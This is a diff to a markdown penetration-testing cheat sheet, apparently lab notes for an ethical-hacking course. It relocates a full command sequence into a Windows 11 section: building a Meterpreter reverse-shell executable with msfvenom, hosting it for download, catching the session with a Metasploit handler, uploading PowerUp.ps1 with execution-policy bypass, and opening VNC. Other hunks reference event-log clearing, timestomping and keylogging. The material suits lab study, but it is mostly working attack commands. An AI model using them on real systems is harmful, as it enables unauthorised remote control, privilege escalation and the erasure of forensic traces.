@@ -58,46 +58,6 @@ set THREADS 11
 run
 ```
 
-# Get Access by VNC
-
-```bash
-# Generate payload
-msfvenom -p windows/meterpreter/reverse_tcp --platform windows -a x86 -f exe LHOST=10.10.1.13 \
-  LPORT=444 -o /home/attacker/Desktop/Test.exe
-
-# Start up Apache httpd for sharing "Test.exe" to Windows.
-cp /home/attacker/Desktop/Test.exe /var/www/html/share/ 
-
-# Enter Metasploit console:
-msfconsole
-
-use exploit/multi/handler
-set payload windows/meterpreter/reverse_tcp
-set LHOST 10.10.1.13
-set LPORT 444
-exploit
-
-# Visit `http://10.10.1.13/share` and download/run `Test.exe` on Windows.
-
-# If the Meterpreter shell is not automatically connected to the session:
-sessions -i 1
-
-# After we have a tunnel to Windows, check if we have access:
-sysinfo
-
-upload /root/PowerSploit/Privesc/PowerUp.ps1 PowerUp.ps1
-shell
-
-# "PowerUp.ps1" is under "c:\Users\Admin\Downloads"
-powershell -ExecutionPolicy Bypass -Command ". .\PowerUp.ps1;Invoke-AllChecks"
-
-# Revert to the Meterpreter session.
-exit
-
-# Exploit VNC vulnerability and access VNC
-run vnc
-```
-
 # System Hacking
 
 | Command | Note |
@@ -183,6 +143,48 @@ getuid
 
 ## Windows 11
 
+### Exploit Client-Side Vulnerabilities and Establish a VNC Session
+
+- https://www.kali.org/tools/powersploit/
+
+```bash
+# Generate payload
+msfvenom -p windows/meterpreter/reverse_tcp --platform windows -a x86 -f exe LHOST=10.10.1.13 \
+  LPORT=444 -o /home/attacker/Desktop/Test.exe
+
+# Start up Apache httpd for sharing "Test.exe" to Windows.
+cp /home/attacker/Desktop/Test.exe /var/www/html/share/ 
+
+# Enter Metasploit console:
+msfconsole
+
+use exploit/multi/handler
+set payload windows/meterpreter/reverse_tcp
+set LHOST 10.10.1.13
+set LPORT 444
+exploit
+
+# Visit `http://10.10.1.13/share` and download/run `Test.exe` on Windows.
+
+# If the Meterpreter shell is not automatically connected to the session:
+sessions -i 1
+
+# After we have a tunnel to Windows, check if we have access:
+sysinfo
+
+upload /root/PowerSploit/Privesc/PowerUp.ps1 PowerUp.ps1
+shell
+
+# "PowerUp.ps1" is under "c:\Users\Admin\Downloads"
+powershell -ExecutionPolicy Bypass -Command ". .\PowerUp.ps1;Invoke-AllChecks"
+
+# Revert to the Meterpreter session.
+exit
+
+# Exploit VNC vulnerability and access VNC
+run vnc
+```
+
 ### Escalate Privileges using Privilege Escalation Tools and Exploit Client-Side Vulnerabilities
 
 - https://github.com/AlessandroZ/BeRoot
@@ -230,6 +232,9 @@ clearev
 ```
 
 ### Hack a Windows Machine using Metasploit and Perform Post-Exploitation using Meterpreter
+
+- https://www.offsec.com/metasploit-unleashed/timestomp/
+- https://www.offsec.com/metasploit-unleashed/keylogging/
 
 ```bash
 # Prepare "C:\Users\Admin\Downloads\Secret.txt" with secret content on Windows 11.
